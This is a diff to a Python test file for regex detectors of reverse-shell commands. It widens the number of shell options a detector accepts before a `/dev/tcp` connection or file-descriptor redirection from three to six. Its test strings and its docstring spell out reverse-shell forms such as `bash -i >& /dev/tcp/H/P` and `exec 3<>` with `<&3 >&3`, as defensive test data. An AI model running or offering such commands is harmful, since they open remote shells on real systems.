@@ -230,7 +230,7 @@ CLEAN: Final[tuple[str, ...]] = (
     f"{SH} >&2 2>&1",
     f"{SH} <&3",
     f"{SH} >&3",
-    f"{SH} -a -b -c -d <&3 >&3",
+    f"{SH} -a -b -c -d -e -f -g <&3 >&3",
     f"{SH} <&3 script >&3",
     f"{BASH}ful <&3 >&3",
     f"{BASH}-x <&3 >&3",
@@ -384,12 +384,14 @@ def test_the_gap_between_two_words_of_a_form_is_bounded(
 
 
 @pytest.mark.parametrize("form", [0, 1, 2])
-def test_a_shell_takes_at_most_three_options_before_what_it_is_connected_to(form: int) -> None:
+def test_a_shell_takes_at_most_six_options_before_what_it_is_connected_to(form: int) -> None:
+    """Three until the final review (RULES-5): `bash --norc --noprofile -i >& /dev/tcp/H/P` is the
+    same shell as `bash -i >& /dev/tcp/H/P`, so six options are read, of either kind."""
     tail = {0: f">& {TCP}{HOST}/{PORT}", 1: "<&3 >&3", 2: "<&3"}[form]
     head = f"exec 3<>{TCP}{HOST}/{PORT}; " if form == 2 else ""
-    options = " -a -b -c"
+    options = " -a -b -c -d -e -f"
     assert _forms()[form].search(f"{head}{SH}{options} {tail}") is not None
-    assert _forms()[form].search(f"{head}{SH}{options} -d {tail}") is None
+    assert _forms()[form].search(f"{head}{SH}{options} -g {tail}") is None
 
 
 def test_a_gap_of_netcat_does_not_cross_a_pipe_a_semicolon_or_an_ampersand() -> None:
